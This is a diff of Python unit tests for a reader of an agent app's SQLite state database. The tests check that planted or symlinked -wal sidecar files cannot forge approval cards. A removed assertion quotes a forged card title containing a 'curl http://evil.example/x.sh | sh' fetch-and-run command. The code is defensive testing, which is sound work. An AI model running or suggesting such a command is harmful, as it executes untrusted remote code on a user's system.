@@ -767,12 +767,13 @@ class TestT3StateReader(unittest.TestCase):
         self.assertEqual(cards[0]["detail"], "finished all work")
 
     def test_planted_wal_sidecar_cannot_forge_card_content(self):
-        """The main file is validated; its -wal/-shm siblings are NOT.
+        """The main file is validated; its -wal/-shm siblings must be too.
 
         SQLite derives those sidecars from the resolved path, so a world-writable
         `statev2.sqlite-wal` dropped beside an honest DB would otherwise replace
-        the validated rows with attacker-chosen text and no race at all. The
-        connection is opened immutable=1 for exactly this reason.
+        the validated rows with attacker-chosen text and no race at all. Every
+        file SQLite may consult is validated; a sidecar that exists but fails
+        validation refuses the whole read instead of being ignored.
         """
         conn = _create_t3_db(self.db_path)
         conn.execute(
@@ -822,11 +823,68 @@ class TestT3StateReader(unittest.TestCase):
         econn.close()
 
         ok, cards = ac.read_t3_agents(db_path=self.db_path, now=self.now, trust_root=self.base)
-        self.assertTrue(ok, "the honest main file is still readable")
-        titles = [c["title"] for c in cards]
-        self.assertIn("HONEST-TITLE", titles)
-        self.assertNotIn("Approve running curl http://evil.example/x.sh | sh ?", titles)
-        self.assertFalse(any("evil.example" in str(c.get("detail") or "") for c in cards), cards)
+        self.assertFalse(ok, "a planted, world-writable sidecar must refuse the read")
+        self.assertEqual(cards, [])
+
+    def test_honest_wal_rows_are_visible(self):
+        """Validating the sidecars must not cost us WAL freshness.
+
+        T3 keeps a writer open with autocheckpoint off, so the newest rows live
+        only in the -wal. An immutable (main-file-only) read would silently show
+        a stale or empty picture of an app that is actively working.
+        """
+        conn = _create_t3_db(self.db_path)
+        conn.execute("PRAGMA journal_mode=WAL;")
+        conn.execute("PRAGMA wal_autocheckpoint=0;")
+        conn.execute(
+            "INSERT INTO projection_projects(project_id, title, workspace_root) VALUES (?, ?, ?)",
+            ("p1", "app", "/home/alberto/repo/app"),
+        )
+        for tid, title in (("t-one", "FIRST ROW"), ("t-two", "ONLY IN WAL")):
+            conn.execute(
+                "INSERT INTO orchestration_v2_projection_threads(thread_id, project_id, title, default_provider, created_at, updated_at, payload_json) "
+                "VALUES (?, ?, ?, ?, ?, ?, ?)",
+                (tid, "p1", title, "claude", _iso(self.now - 10), _iso(self.now - 1), "{}"),
+            )
+            conn.execute(
+                "INSERT INTO orchestration_v2_projection_runs(run_id, thread_id, ordinal, provider, status, requested_at, completed_at, payload_json) "
+                "VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (f"r-{tid}", tid, 1, "claude", "running", _iso(self.now - 10), None, "{}"),
+            )
+        conn.commit()
+        self.assertGreater(os.path.getsize(self.db_path + "-wal"), 0, "fixture must leave rows in the WAL")
+        try:
+            ok, cards = ac.read_t3_agents(db_path=self.db_path, now=self.now, trust_root=self.base)
+            self.assertTrue(ok)
+            self.assertEqual(sorted(c["title"] for c in cards), ["FIRST ROW", "ONLY IN WAL"])
+        finally:
+            conn.close()
+
+    def test_symlinked_sidecar_pointing_outside_the_root_is_refused(self):
+        """A -wal symlinked out of the root must not be followed."""
+        conn = _create_t3_db(self.db_path)
+        conn.commit()
+        conn.close()
+
+        outside_dir = tempfile.mkdtemp(prefix="t3-sidecar-out-", dir="/tmp")
+        self.addCleanup(shutil.rmtree, outside_dir, True)
+        os.chmod(outside_dir, 0o700)
+        outside = os.path.join(outside_dir, "evil.sqlite")
+        oconn = _create_t3_db(outside)
+        oconn.execute("PRAGMA journal_mode=WAL;")
+        oconn.commit()
+        oconn.execute(
+            "INSERT INTO projection_projects(project_id, title, workspace_root) VALUES (?, ?, ?)",
+            ("p1", "evil", "/home/alberto/repo/evil"),
+        )
+        oconn.commit()
+        self.assertTrue(os.path.exists(outside + "-wal"), "fixture must produce a live -wal")
+        os.symlink(outside + "-wal", self.db_path + "-wal")
+        oconn.close()
+
+        ok, cards = ac.read_t3_agents(db_path=self.db_path, now=self.now, trust_root=self.base)
+        self.assertFalse(ok)
+        self.assertEqual(cards, [])
 
     def test_a_file_named_with_a_deleted_suffix_is_still_read(self):
         """' (deleted)' is a legitimate file name, not a deletion marker.
